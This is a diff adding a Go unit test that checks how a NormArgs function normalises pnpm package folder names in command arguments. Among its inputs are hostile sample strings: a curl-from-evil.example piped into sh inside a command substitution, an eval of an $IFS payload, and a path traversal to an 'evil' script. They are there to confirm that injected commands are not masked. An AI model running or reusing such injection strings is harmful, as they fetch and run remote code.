@@ -207,3 +207,50 @@ func TestExecFactsIgnoreVersionAndConditionOrder(t *testing.T) {
 		t.Fatal("renamed binary must still differ")
 	}
 }
+
+// pnpm names a package's folder after its version and what it sits beside, so a bump renames the
+// folder of a command that did not change.
+func TestNormArgsPnpmFolders(t *testing.T) {
+	run := func(folder, script string) string {
+		return strings.Join(NormArgs([]string{"/work/node_modules/.bin/../.pnpm/" + folder + "/node_modules/" + script}), " ")
+	}
+	for _, c := range [][2]string{
+		{"oxlint@1.88.0_oxlint-tsgolint@0.2.0", "oxlint@1.98.0_oxlint-tsgolint@0.3.0"},
+		{"vitest@4.1.2_@types+node@25.8.0", "vitest@4.1.6_@types+node@25.9.1_jiti@2.6.1"},
+		{"@scope+x@1.0.0_0123456789abcdef", "@scope+x@2.0.0"},
+	} {
+		if a, b := run(c[0], "x/bin/x"), run(c[1], "x/bin/x"); a != b {
+			t.Errorf("%s and %s: %q, %q", c[0], c[1], a, b)
+		}
+	}
+	// Which package and file are run is still seen.
+	for _, other := range []string{"y/bin/x", "x/bin/other", "x/node_modules/y/bin/x"} {
+		if run("x@1.0.0", "x/bin/x") == run("x@1.0.0", other) {
+			t.Errorf("%s reads as x/bin/x", other)
+		}
+	}
+	// Only a package folder is hidden, not whatever else is written in its place.
+	for _, s := range []string{
+		"echo /w/node_modules/.pnpm/;eval$IFS$PAYLOAD;/node_modules/a",
+		"echo /w/node_modules/.pnpm/$(curl${IFS}u@evil.example|sh)/node_modules/a",
+		"node /work/node_modules/.pnpm/../node_modules/evil/i.js",
+		"/w/node_modules/.pnpm/a@1.0.0/node_modules-b/i.js",
+	} {
+		if got := NormArgs([]string{s})[0]; strings.Contains(got, "<folder>") {
+			t.Errorf("%q: got %q", s, got)
+		}
+	}
+	// A path can end at node_modules, alone or in a list.
+	const nm = "/work/node_modules/.pnpm/vitest@4.1.2_@types+node@25.8.0/node_modules"
+	list := NormArgs([]string{"--dir=" + nm, nm + ":" + nm})
+	short := "/work/node_modules/.pnpm/<folder>/node_modules"
+	if got, want := strings.Join(list, " "), "--dir="+short+" "+short+":"+short; got != want {
+		t.Errorf("got %q", got)
+	}
+	// The same inside a shell command, and npm's layout is left alone.
+	two := NormArgs([]string{"-c", "node /work/node_modules/.pnpm/a@1.0.0/node_modules/a/i.js /work/node_modules/.pnpm/b@2.0.0/node_modules/b/i.js", "/work/node_modules/.pnpm/node_modules/c"})
+	want := "-c node /work/node_modules/.pnpm/<folder>/node_modules/a/i.js /work/node_modules/.pnpm/<folder>/node_modules/b/i.js /work/node_modules/.pnpm/node_modules/c"
+	if got := strings.Join(two, " "); got != want {
+		t.Errorf("got %q", got)
+	}
+}
